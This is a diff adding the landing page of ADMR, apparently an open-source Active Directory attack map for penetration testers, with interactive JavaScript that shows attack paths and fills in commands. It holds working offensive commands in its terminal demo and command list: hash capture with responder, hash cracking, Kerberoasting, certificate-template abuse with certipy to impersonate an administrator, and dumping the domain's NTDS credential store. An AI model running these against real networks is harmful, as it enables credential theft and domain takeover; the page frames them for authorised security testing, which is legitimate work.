@@ -1,0 +1,375 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ADMR, the live Active Directory attack map</title>
+<meta name="description" content="Explore Active Directory attack paths: pick what you have and follow the arrows to Domain Admin.">
+<link rel="icon" href="../assets/img/favicon.png">
+<style>
+{% raw %}
+:root{--bg:#0b0e14;--panel:#121722;--line:#232b3a;--text:#e6ebf5;--soft:#8c97ab;--c1:#53dfdd;--c2:#a882ff;--c3:#e178e1}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--text);font:16px/1.6 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;overflow-x:hidden}
+code,pre,.mono{font-family:ui-monospace,"JetBrains Mono","Fira Code",Consolas,monospace}
+a{color:inherit;text-decoration:none}
+nav{position:sticky;top:0;z-index:9;display:flex;gap:1.6rem;align-items:center;padding:.8rem 6vw;background:rgba(11,14,20,.8);backdrop-filter:blur(10px);border-bottom:1px solid var(--line)}
+nav b{font-size:1.2rem;letter-spacing:.14em;margin-right:auto}
+nav a{color:var(--soft);font-size:.9rem}nav a:hover{color:var(--c1)}
+.wrap{max-width:1240px;margin:0 auto;padding:0 24px}
+header{position:relative;min-height:88vh;display:flex;align-items:center}
+#net{position:absolute;inset:0;width:100%;height:100%;opacity:.55}
+.hero{position:relative;display:grid;grid-template-columns:1fr 1.05fr;gap:3rem;align-items:center;width:100%}
+h1{font-size:clamp(2.4rem,5vw,4.2rem);line-height:1.05;letter-spacing:-.03em}
+h1 span{background:linear-gradient(90deg,var(--c1),var(--c2),var(--c3),var(--c1));background-size:300% 100%;-webkit-background-clip:text;background-clip:text;color:transparent;animation:flow 6s linear infinite}
+@keyframes flow{to{background-position:300% 0}}
+.lead{color:var(--soft);margin:1.2rem 0 2rem;font-size:1.1rem;max-width:34rem}
+.btn{display:inline-block;padding:.75rem 1.4rem;border-radius:.6rem;border:1px solid var(--line);font-weight:600;cursor:pointer;background:var(--panel);color:var(--text);font-size:.95rem;transition:.18s}
+.btn:hover{transform:translateY(-2px);border-color:var(--c1)}
+.btn.main{background:linear-gradient(90deg,var(--c1),var(--c2));border:0;color:#08101a}
+.term{background:#07090e;border:1px solid var(--line);border-radius:.9rem;box-shadow:0 30px 80px rgba(0,0,0,.55),0 0 60px rgba(83,223,221,.08);overflow:hidden}
+.term-bar{display:flex;gap:.45rem;align-items:center;padding:.6rem .9rem;border-bottom:1px solid var(--line)}
+.term-bar i{width:.7rem;height:.7rem;border-radius:50%;background:#2c3446}
+.term-bar em{margin-left:auto;font-style:normal;font-size:.75rem;font-weight:700;padding:.1rem .6rem;border-radius:1rem;color:#08101a;transition:background .4s}
+.term pre{height:17rem;padding:1rem 1.1rem;font-size:.82rem;white-space:pre-wrap;word-break:break-all;overflow:hidden}
+.term .note{color:var(--soft)}.term .got{color:#44cf6e}
+.cur{display:inline-block;width:.55em;height:1.1em;vertical-align:text-bottom;background:var(--c1);animation:blink 1s steps(1) infinite}
+@keyframes blink{50%{opacity:0}}
+section{padding:5rem 0 1rem}
+h2{font-size:clamp(1.7rem,3vw,2.4rem);letter-spacing:-.02em}
+.sub{color:var(--soft);margin:.3rem 0 1.6rem}
+.chips{display:flex;flex-wrap:wrap;gap:.5rem;margin-bottom:1rem}
+.chip{padding:.45rem 1rem;border-radius:2rem;border:1px solid var(--c);background:transparent;color:var(--text);cursor:pointer;font-size:.88rem;transition:.18s}
+.chip:hover,.chip.on{background:var(--c);color:#08101a;font-weight:700}
+.explore{display:grid;grid-template-columns:1fr 300px;gap:1rem}
+.board,.side{background:var(--panel);border:1px solid var(--line);border-radius:.9rem}
+.board{overflow:auto;display:grid;align-content:center;padding:.6rem 0}
+#map{display:block;width:100%;min-width:760px}
+.node{cursor:pointer;transition:opacity .25s}
+.node rect{fill:#0e121b;stroke:var(--c);stroke-width:12;transition:fill .25s,filter .25s}
+.node:hover rect,.node:focus-visible rect{fill:#1b2231}
+.node:focus{outline:none}
+.node text{fill:var(--text);font-size:110px;font-weight:700;text-anchor:middle;pointer-events:none}
+.node.on rect{fill:var(--c);filter:drop-shadow(0 0 60px var(--c))}
+.node.on text{fill:#08101a}
+.edge{fill:none;stroke:var(--c);stroke-width:9;opacity:.2;transition:opacity .25s}
+.picked .node{opacity:.45}.picked .node.on,.picked .node.near{opacity:1}
+.picked .edge{opacity:.07}
+.picked .edge.out{opacity:1;stroke-width:18;stroke-dasharray:60 45;animation:march .8s linear infinite}
+@keyframes march{to{stroke-dashoffset:-105}}
+.side{padding:1.2rem;max-height:720px;overflow:auto}
+.side h3{font-size:1.15rem;border-left:.3rem solid var(--c);padding-left:.7rem;line-height:1.3}
+.side p{color:var(--soft);font-size:.9rem;margin:.6rem 0}
+.side h4{margin:1.1rem 0 .4rem;font-size:.72rem;letter-spacing:.12em;text-transform:uppercase;color:var(--soft)}
+.side ul{list-style:none;font-size:.86rem}
+.side li{padding:.28rem 0;border-bottom:1px solid var(--line)}
+.side .chip{font-size:.75rem;padding:.25rem .7rem}
+.side .btn{width:100%;margin-top:1rem;font-size:.85rem}
+.route{display:flex;flex-wrap:wrap;gap:.3rem;align-items:center;margin-top:.6rem;font-size:.8rem}
+.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:1rem;margin-top:1rem}
+.stat{background:var(--panel);border:1px solid var(--line);border-radius:.9rem;padding:1.2rem;text-align:center}
+.stat b{display:block;font-size:2.4rem;line-height:1.1;background:linear-gradient(90deg,var(--c1),var(--c2));-webkit-background-clip:text;background-clip:text;color:transparent}
+.stat span{color:var(--soft);font-size:.85rem}
+.fill{display:grid;grid-template-columns:300px 1fr;gap:1rem}
+.fields{background:var(--panel);border:1px solid var(--line);border-radius:.9rem;padding:1.1rem}
+.fields label{display:block;font-size:.78rem;color:var(--soft);margin:.6rem 0 .2rem}
+.fields input{width:100%;background:#07090e;border:1px solid var(--line);border-radius:.45rem;color:var(--text);padding:.5rem .6rem;font:inherit;font-size:.9rem}
+.fields input:focus{outline:none;border-color:var(--c1)}
+.cmd{position:relative;background:#07090e;border:1px solid var(--line);border-radius:.7rem;padding:1rem 5.5rem 1rem 1rem;margin-bottom:.7rem;font-size:.84rem;white-space:pre-wrap;word-break:break-all}
+.cmd mark{background:none;color:var(--c1);font-weight:700}
+.copy{position:absolute;top:.6rem;right:.6rem;padding:.25rem .7rem;font-size:.75rem}
+.shot{width:100%;border-radius:.9rem;border:1px solid var(--line);box-shadow:0 30px 70px rgba(0,0,0,.5);display:block}
+.steps{display:grid;grid-template-columns:repeat(3,1fr);gap:1rem;margin:1.5rem 0}
+.step{background:var(--panel);border:1px solid var(--line);border-radius:.9rem;padding:1.1rem;font-size:.9rem}
+.step code{color:var(--c1);font-size:.8rem;word-break:break-all}
+footer{margin-top:5rem;border-top:1px solid var(--line);padding:2.5rem 0;color:var(--soft);font-size:.88rem}
+footer a{color:var(--text);border-bottom:1px solid var(--line)}
+.reveal{opacity:0;transform:translateY(24px);transition:.7s}.reveal.seen{opacity:1;transform:none}
+@media(max-width:900px){.hero,.explore,.fill,.steps,.stats{grid-template-columns:1fr}nav a{display:none}}
+@media(prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}.reveal{opacity:1;transform:none}}
+{% endraw %}
+</style>
+</head>
+<body>
+<nav><b>ADMR</b><a href="#explore">The map</a><a href="#fill">Try it</a><a href="#plugin">Plugin</a><a href="https://github.com/TheImposterz/ADMR">GitHub</a></nav>
+
+<header><canvas id="net"></canvas><div class="wrap hero">
+<div>
+<h1>Compromise,<br><span>à la carte.</span></h1>
+<p class="lead">Pick what you have. Follow the arrows. The Active Directory attack map that shows the next move, with the command ready to paste.</p>
+<a class="btn main" href="#explore">Explore the map</a>
+<a class="btn" href="https://github.com/TheImposterz/ADMR">Get ADMR</a>
+</div>
+<div class="term"><div class="term-bar"><i></i><i></i><i></i><em id="stage"></em></div><pre id="screen"></pre></div>
+</div></header>
+
+<main class="wrap">
+<section id="explore">
+<h2>What do you have?</h2>
+<p class="sub">Choose a starting point or click any box. Lit arrows show where you can go next.</p>
+<div class="chips" id="starts"></div>
+<div class="explore">
+<div class="board"><svg id="map" role="group" aria-label="Attack map"></svg></div>
+<aside class="side" id="side" aria-live="polite"></aside>
+</div>
+<div class="stats" id="stats"></div>
+</section>
+
+<section id="fill" class="reveal">
+<h2>Type once, paste everywhere</h2>
+<p class="sub">Change a value and watch the commands follow. Nothing is stored or sent: this runs in your browser only.</p>
+<div class="fill">
+<div class="fields">
+<label for="v-domain">Domain</label><input id="v-domain" value="corp.local">
+<label for="v-dc_ip">Domain controller IP</label><input id="v-dc_ip" value="10.10.10.5">
+<label for="v-user">User</label><input id="v-user" value="jdoe">
+<label for="v-password">Password</label><input id="v-password" value="Summer2026!">
+</div>
+<div id="cmds"></div>
+</div>
+</section>
+
+<section id="plugin" class="reveal">
+<h2>The same thing, inside Obsidian</h2>
+<p class="sub">The ADMR Variables plugin fills every card of the real map with your values.</p>
+<img class="shot" src="../assets/img/plugin.png" alt="The ADMR Variables plugin in Obsidian" loading="lazy">
+<div class="steps">
+<div class="step"><b>1. Clone</b><br><code>git clone https://github.com/TheImposterz/ADMR.git</code></div>
+<div class="step"><b>2. Install the plugin</b><br><code>./obsidian-plugin/install.sh</code></div>
+<div class="step"><b>3. Open in Obsidian</b><br>Open the folder as a vault, then enable ADMR Variables in Settings, Community plugins.</div>
+</div>
+</section>
+</main>
+
+<footer><div class="wrap">
+<p>Built by <a href="https://github.com/bl4ckarch">@bl4ckarch</a> and <a href="https://github.com/gr0bot">@gr0bot</a>, with a contribution from <a href="https://github.com/Macbucheron1">@Macbucheron1</a>. GPLv3.</p>
+<p>Thanks to <a href="https://github.com/Orange-Cyberdefense/ocd-mindmaps">OCD mindmaps</a>, <a href="https://www.thehacker.recipes/">The Hacker Recipes</a>, <a href="https://hideandsec.sh/books/cheatsheets-82c/page/active-directory/">HideAndSec</a> and <a href="https://www.2600.eu/">Ecole 2600</a>.</p>
+<p>For security testing you have written permission to perform. <a href="../">Classic home page</a></p>
+</div></footer>
+
+<script>
+{% include "partials/admr-data.js" %}
+</script>
+<script>
+{% raw %}
+(() => {
+const D = window.ADMR, $ = (s) => document.querySelector(s), NS = "http://www.w3.org/2000/svg";
+const still = matchMedia("(prefers-reduced-motion: reduce)").matches;
+const byId = Object.fromEntries(D.nodes.map((n) => [n.id, n]));
+const nice = (id) => id === "PERSISTANCE" ? "PERSISTENCE" : id;
+const el = (tag, attrs = {}, text) => { const e = document.createElement(tag); Object.assign(e, attrs); if (text) e.textContent = text; return e; };
+const svg = (tag, attrs) => { const e = document.createElementNS(NS, tag); for (const k in attrs) e.setAttribute(k, attrs[k]); return e; };
+const next = (id) => D.edges.filter((e) => e[0] === id).map((e) => e[1]);
+const prev = (id) => D.edges.filter((e) => e[1] === id).map((e) => e[0]);
+
+/* map */
+const W = 1100, H = 460, map = $("#map");
+const xs = D.nodes.map((n) => n.x), ys = D.nodes.map((n) => n.y);
+const x0 = Math.min(...xs) - 260, y0 = Math.min(...ys) - 160;
+map.setAttribute("viewBox", `${x0} ${y0} ${Math.max(...xs) - x0 + W + 260} ${Math.max(...ys) - y0 + H + 160}`);
+const edgeEls = D.edges.map(([a, b]) => {
+  const s = byId[a], t = byId[b], sy = s.y + H / 2, ty = t.y + H / 2;
+  let d;
+  if (s.x === t.x) d = `M${s.x + W} ${sy}C${s.x + W + 320} ${sy} ${t.x + W + 320} ${ty} ${t.x + W} ${ty}`;
+  else {
+    const right = t.x > s.x, sx = s.x + (right ? W : 0), tx = t.x + (right ? 0 : W), k = (tx - sx) / 2 || 200;
+    d = `M${sx} ${sy}C${sx + k} ${sy} ${tx - k} ${ty} ${tx} ${ty}`;
+  }
+  const p = svg("path", { d, class: "edge" });
+  p.style.setProperty("--c", t.colour);
+  map.append(p);
+  return { a, b, p };
+});
+const wrapName = (name) => {
+  const lines = [""];
+  for (const w of name.split(" ")) {
+    if ((lines.at(-1) + " " + w).trim().length > 16 && lines.at(-1)) lines.push(w);
+    else lines[lines.length - 1] = (lines.at(-1) + " " + w).trim();
+  }
+  return lines;
+};
+const nodeEls = D.nodes.map((n) => {
+  const g = svg("g", { class: "node", tabindex: 0, role: "button", "aria-label": nice(n.id) });
+  g.style.setProperty("--c", n.colour);
+  g.append(svg("rect", { x: n.x, y: n.y, width: W, height: H, rx: 70 }));
+  const lines = wrapName(nice(n.id));
+  const t = svg("text", {});
+  lines.forEach((line, i) => {
+    const s = svg("tspan", { x: n.x + W / 2, y: n.y + H / 2 + 34 + (i - (lines.length - 1) / 2) * 128 });
+    s.textContent = line;
+    t.append(s);
+  });
+  g.append(t);
+  g.onclick = () => pick(n.id);
+  g.onkeydown = (e) => { if (e.key === "Enter" || e.key === " ") { e.preventDefault(); pick(n.id); } };
+  map.append(g);
+  return { id: n.id, g };
+});
+
+function light(nodes, edges) {
+  map.classList.toggle("picked", nodes.size > 0);
+  for (const n of nodeEls) { n.g.classList.toggle("on", n.id === [...nodes][0]); n.g.classList.toggle("near", nodes.has(n.id)); }
+  for (const e of edgeEls) e.p.classList.toggle("out", edges.has(e.a + ">" + e.b));
+}
+
+const chip = (id, label) => {
+  const b = el("button", { className: "chip", type: "button" }, label || nice(id));
+  b.style.setProperty("--c", byId[id].colour);
+  b.dataset.id = id;
+  b.onclick = () => pick(id);
+  return b;
+};
+
+function shortest(from, to) {
+  const queue = [[from]], seen = new Set([from]);
+  while (queue.length) {
+    const path = queue.shift(), last = path.at(-1);
+    if (last === to) return path;
+    for (const n of next(last)) if (!seen.has(n)) { seen.add(n); queue.push([...path, n]); }
+  }
+  return null;
+}
+
+function pick(id) {
+  const n = byId[id], out = next(id);
+  light(new Set([id, ...out]), new Set(out.map((o) => id + ">" + o)));
+  for (const c of $("#starts").children) c.classList.toggle("on", c.dataset.id === id);
+  const side = $("#side");
+  side.replaceChildren();
+  side.style.setProperty("--c", n.colour);
+  side.append(el("h3", {}, nice(id)), el("p", {}, n.about));
+  const block = (title, ids) => {
+    if (!ids.length) return;
+    const box = el("div", { className: "chips" });
+    ids.forEach((i) => box.append(chip(i)));
+    side.append(el("h4", {}, title), box);
+  };
+  block("Leads to", out);
+  if (id !== "GOT DOMAIN ADMIN ACCESS") {
+    const path = shortest(id, "GOT DOMAIN ADMIN ACCESS");
+    if (path) {
+      const b = el("button", { className: "btn", type: "button" }, "Show a shortest route to Domain Admin");
+      b.onclick = () => {
+        light(new Set(path), new Set(path.slice(1).map((p, i) => path[i] + ">" + p)));
+        const route = el("div", { className: "route" });
+        path.forEach((p, i) => { if (i) route.append("→"); route.append(chip(p)); });
+        b.replaceWith(route);
+      };
+      side.append(b);
+    }
+  }
+  if (n.items.length) {
+    const list = el("ul");
+    n.items.forEach((t) => list.append(el("li", {}, t)));
+    side.append(el("h4", {}, `${n.items.length} techniques`), list);
+  }
+  block("Comes from", prev(id));
+}
+
+for (const [id, label] of [["NO CREDENTIALS", "Nothing"], ["GOT USERNAME", "A username"], ["CRACKING HASH", "A hash"],
+  ["GOT CREDENTIALS", "Credentials"], ["GOT LOW ACCESS", "A shell"], ["GOT LOCAL ADMIN ACCESS", "Local admin"], ["GOT DOMAIN ADMIN ACCESS", "Domain admin"]])
+  $("#starts").append(chip(id, label));
+pick(decodeURIComponent(location.hash.startsWith("#node=") ? location.hash.slice(6) : "") in byId ? decodeURIComponent(location.hash.slice(6)) : "NO CREDENTIALS");
+
+/* counters */
+for (const [k, label] of [["commands", "commands ready to paste"], ["techniques", "techniques and entries"], ["canvases", "attack canvases"]]) {
+  const box = el("div", { className: "stat" }), num = el("b", {}, "0");
+  box.append(num, el("span", {}, label));
+  $("#stats").append(box);
+  new IntersectionObserver(([e], o) => {
+    if (!e.isIntersecting) return;
+    o.disconnect();
+    const end = D.stats[k], t0 = performance.now();
+    const step = (t) => { const p = still ? 1 : Math.min((t - t0) / 1200, 1); num.textContent = Math.round(end * (1 - (1 - p) ** 3)); if (p < 1) requestAnimationFrame(step); };
+    requestAnimationFrame(step);
+  }).observe(box);
+}
+
+/* terminal */
+const STEPS = [
+  ["MITM (LISTEN & RELAY)", "# answer for a name that does not exist", 'responder -I "$interface"', "[+] NetNTLMv2 hash captured"],
+  ["CRACKING HASH", "# crack it", 'hashcat -a 0 -m 5600 "$hash" "$wordlist"', "[+] password recovered"],
+  ["GOT CREDENTIALS", "# look for bad certificate templates", 'certipy find -u "$user"@"$domain" -p "$password" -dc-ip "$dc_ip" -vulnerable', "[+] ESC1 template found"],
+  ["ADCS ABUSE", "# request a certificate as the administrator", 'certipy req -u "$user"@"$domain" -p "$password" -ca "$ca_name" -template "$template" -upn "$target_user"@"$domain"', "[+] certificate saved"],
+  ["GOT DOMAIN ADMIN ACCESS", "# dump the directory", 'nxc smb "$dc_ip" -u "$user" -p "$password" -d "$domain" --ntds', "[+] Domain Admin"],
+];
+const screen = $("#screen"), stage = $("#stage"), wait = (ms) => new Promise((r) => setTimeout(r, ms));
+async function play() {
+  for (;;) {
+    screen.textContent = "";
+    for (const [id, note, cmd, got] of STEPS) {
+      stage.textContent = nice(id); stage.style.background = byId[id].colour;
+      screen.append(el("span", { className: "note" }, note + "\n"), "$ ");
+      const typed = document.createTextNode(""), cursor = el("span", { className: "cur" });
+      screen.append(typed, cursor);
+      if (still) typed.data = cmd;
+      else for (const ch of cmd) { typed.data += ch; screen.scrollTop = screen.scrollHeight; await wait(18); }
+      await wait(350); cursor.remove();
+      screen.append("\n", el("span", { className: "got" }, got + "\n\n"));
+      screen.scrollTop = screen.scrollHeight;
+      await wait(900);
+    }
+    if (still) return;
+    await wait(3500);
+  }
+}
+play();
+
+/* live commands */
+const quote = (v) => /^[\w@%+=:,.\/-]+$/.test(v) ? v : "'" + v.replace(/'/g, "'\\''") + "'";
+const COMMANDS = [
+  'nxc smb $dc_ip -u $user -p $password -d $domain --shares',
+  'GetUserSPNs.py -request -dc-ip $dc_ip $domain/$user:$password',
+  'certipy find -u $user@$domain -p $password -dc-ip $dc_ip -vulnerable',
+  'nxc smb $dc_ip -u $user -p $password -d $domain --ntds',
+];
+function fill() {
+  $("#cmds").replaceChildren(...COMMANDS.map((c) => {
+    const pre = el("pre", { className: "cmd" });
+    let plain = "";
+    for (const part of c.split(/(\$\w+)/)) {
+      const input = part.startsWith("$") && $("#v-" + part.slice(1));
+      const value = input && input.value ? quote(input.value) : part;
+      plain += value;
+      pre.append(input ? el("mark", {}, value) : part);
+    }
+    const copy = el("button", { className: "btn copy", type: "button" }, "Copy");
+    copy.onclick = () => navigator.clipboard.writeText(plain).then(() => { copy.textContent = "Copied"; setTimeout(() => (copy.textContent = "Copy"), 1200); });
+    pre.append(copy);
+    return pre;
+  }));
+}
+document.querySelectorAll(".fields input").forEach((i) => (i.oninput = fill));
+fill();
+
+/* reveal on scroll */
+const seen = new IntersectionObserver((es) => es.forEach((e) => e.isIntersecting && e.target.classList.add("seen")), { threshold: 0.08 });
+document.querySelectorAll(".reveal").forEach((s) => seen.observe(s));
+
+/* drifting network behind the title */
+const cv = $("#net"), g = cv.getContext("2d");
+let pts = [];
+const size = () => {
+  cv.width = cv.offsetWidth; cv.height = cv.offsetHeight;
+  pts = Array.from({ length: Math.min(80, Math.round(cv.width / 18)) }, () => ({ x: Math.random() * cv.width, y: Math.random() * cv.height, dx: Math.random() * .4 - .2, dy: Math.random() * .4 - .2 }));
+};
+const draw = () => {
+  g.clearRect(0, 0, cv.width, cv.height);
+  for (const p of pts) {
+    if (!still) { p.x = (p.x + p.dx + cv.width) % cv.width; p.y = (p.y + p.dy + cv.height) % cv.height; }
+    g.fillStyle = "#53dfdd"; g.fillRect(p.x, p.y, 2, 2);
+    for (const q of pts) {
+      const d = Math.hypot(p.x - q.x, p.y - q.y);
+      if (d < 120) { g.strokeStyle = `rgba(168,130,255,${(1 - d / 120) * .25})`; g.beginPath(); g.moveTo(p.x, p.y); g.lineTo(q.x, q.y); g.stroke(); }
+    }
+  }
+  if (!still) requestAnimationFrame(draw);
+};
+addEventListener("resize", size);
+size(); draw();
+})();
+{% endraw %}
+</script>
+</body>
+</html>
